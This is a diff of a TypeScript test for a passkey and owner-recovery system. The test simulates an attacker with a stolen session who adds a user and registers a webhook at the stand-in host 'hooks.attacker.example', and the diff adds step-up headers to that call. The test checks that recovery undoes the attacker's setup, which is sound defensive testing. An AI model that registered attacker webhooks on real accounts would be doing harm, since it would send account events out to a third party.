@@ -6,7 +6,7 @@ import { describe, expect, it } from "vitest";
 import { softPasskey } from "../src/metal/softPasskey.js";
 import type { NewConnectedAccount, PlatformRail } from "../src/airwallex/platform.js";
 import { checkBinding } from "../src/airwallex/binding.js";
-import { issueRecovery, ORIGIN, RP, testCloud, type TestCloud } from "./support/cloud.js";
+import { issueRecovery, ORIGIN, RP, testCloud, type TestCloud, stepUpHeaders } from "./support/cloud.js";
 import { PLATFORM_PRIVATE_KEY, PLATFORM_PUBLIC_KEY, PURSER_FEE_ACCOUNT } from "./support/platformBinding.js";
 
 const b64u = (u: Uint8Array) => Buffer.from(u).toString("base64url");
@@ -46,7 +46,7 @@ describe("RT6-R an owner recovery ends what the holder of the lost passkey set u
       expect((await redeem(c, "acme", e2.json as { enrolment_id: string; token: string })).status).toBe(201);
       const cfo = await c.req("POST", "/v1/users", { key: atk.session, body: { display_name: "cfo", role: "cfo" } });
       const pending = await c.req("POST", `/v1/users/${cfo.json.id as string}/enrolment`, { key: atk.session });
-      await c.req("POST", "/v1/webhook", { key: atk.session, body: { url: "https://hooks.attacker.example/in" } });
+      await c.req("POST", "/v1/webhook", { key: atk.session, headers: await stepUpHeaders(c, atk.session, t.ownerPasskey), body: { url: "https://hooks.attacker.example/in" } });
       const r = await issue(c, t.id, t.owner);
       const e = await c.req("POST", `/v1/users/${t.owner}/enrolment`, { key: r.json.recovery_key as string });
       const fresh = await redeem(c, "acme", e.json as { enrolment_id: string; token: string });
